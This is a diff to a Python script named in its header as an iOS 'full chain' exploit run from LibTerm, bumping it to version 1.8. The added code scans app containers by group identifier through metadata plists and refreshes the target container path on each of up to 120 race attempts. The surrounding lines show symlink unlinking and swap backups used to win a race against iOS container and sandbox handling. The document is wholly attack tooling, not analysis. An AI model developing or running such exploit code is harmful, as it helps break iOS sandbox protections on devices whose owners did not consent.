@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v1.7: race diagnostics (qtest 0xA300000000 + res/dt_swap/dur per attempt).
+# v1.8: race now refreshes container path every attempt (MCM container UUID drift).
 # Usage:  python3 hotd0g_full.py --version
 #         python3 hotd0g_full.py --probe
 #         python3 hotd0g_full.py --adv
@@ -12,7 +12,7 @@ import os
 import sys
 import threading
 
-VERSION = "1.7"
+VERSION = "1.8"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
@@ -793,6 +793,22 @@ if RACE:
             p3, "yes" if tok3 else "no"))
     except Exception as ex:
         log("[!] qtest:", repr(ex))
+    try:
+        import plistlib
+        names = []
+        for nm in os.listdir(AP):
+            meta = AP + "/" + nm + "/.com.apple.mobile_container_manager.metadata.plist"
+            if os.path.exists(meta):
+                try:
+                    with open(meta, "rb") as fh:
+                        md = plistlib.load(fh)
+                    if md.get("MCMMetadataIdentifier") == grp:
+                        names.append(nm)
+                except Exception:
+                    pass
+        log("[*] containers with group id:", names)
+    except Exception as ex:
+        log("[!] container scan:", repr(ex))
 
     # recover leftovers from an interrupted attempt
     try:
@@ -821,6 +837,19 @@ if RACE:
     token = None
     try:
         for attempt in range(120):
+            try:
+                np, _ = _q(grp, 0, 0x900000001)
+            except Exception as ex:
+                np = None
+                log("[!] refresh container:", repr(ex))
+            if not np:
+                log("[!] refresh: no container path; stopping")
+                break
+            if np != container:
+                log("[*] container drifted:", container, "->", np)
+                container = np
+                backup = AP + "/.hotd0g_swap_backup_" + os.path.basename(container)
+
             if os.path.islink(container):
                 os.unlink(container)
             if os.path.exists(backup) and not os.path.exists(container):
